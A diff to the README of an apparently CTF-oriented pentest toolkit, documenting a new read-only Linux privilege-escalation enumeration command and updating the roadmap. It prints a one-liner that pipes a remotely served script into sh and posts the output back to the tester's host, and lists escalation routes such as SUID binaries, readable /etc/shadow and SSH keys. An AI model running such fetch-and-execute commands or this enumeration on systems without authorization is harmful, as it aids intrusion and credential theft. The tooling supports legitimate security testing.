@@ -392,6 +392,39 @@ toolkit recon 10.10.42.17 -p 80 -m web \
   -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt
 ```
 
+### Privilege escalation (`privesc`)
+
+Once you have a shell on a box, `privesc` runs a **read-only** collector on the target and ranks
+the most likely routes to root - the same "Where to start" idea as `recon`. It runs no exploits
+and changes nothing on the target (no files written, no packages installed); you can read the
+script first with `--script`.
+
+It checks: `sudo -l` rights (mapped to GTFOBins shell escapes), SUID/SGID binaries, file
+capabilities (`cap_setuid`...), cron jobs and writable cron scripts, writable systemd units,
+dangerous group membership (docker, lxd, disk, shadow, adm), writable critical files
+(`/etc/passwd`, `/etc/sudoers`), readable `/etc/shadow`, NFS `no_root_squash` exports, readable
+SSH keys and configs with passwords, and the sudo/kernel version (Baron Samedit, PwnKit, Dirty
+Pipe - flagged to confirm, never assumed).
+
+Three ways to collect, pick whichever suits the box:
+
+```bash
+# 1. Serve the collector over HTTP; paste the one-liner in your shell on the target
+toolkit privesc --serve
+#    -> prints:  curl -s http://10.9.1.5:8000/c | sh | curl -s --data-binary @- http://10.9.1.5:8000/r
+
+# 2. Collect over an existing SSH login
+toolkit privesc --ssh bob@10.10.42.17
+
+# 3. Analyze collector output you captured yourself
+toolkit privesc --script > collect.sh     # read it, copy it to the target, run it, save the output
+toolkit privesc --file collect-out.txt
+```
+
+The report lands next to recon's, in `results/<name>/privesc.md` (plus `privesc.json`). It won't
+match LinPEAS for coverage - it's a cleaner, ranked front end for the checks that win most boxes,
+built into the toolkit you already use.
+
 ### Output
 
 **Where it goes:** every run creates `results/<target>/` - for example `results/10.10.42.17/` -
@@ -464,13 +497,15 @@ on Python 3.9-3.14.
 
 ## Roadmap
 
-`recon` is the first command. Planned, roughly in order:
+`recon` and `privesc` are built. Planned next, roughly in order:
 
 - `scan` - raw-socket port scanner
-- `privesc` - Linux privilege-escalation enumeration (sudo -l, SUID, cron, writable paths)
 - `report` - log commands and screenshots during a box, export an engagement report
 - `web` - deeper web checks (headers, CMS-specific enumeration)
 - `hash`, `wordlist`, `shell`, `loot`, `vpn`
+
+Done: `recon` (staged nmap + service modules + report), `privesc` (ranked Linux
+privilege-escalation enumeration).
 
 ## License
 
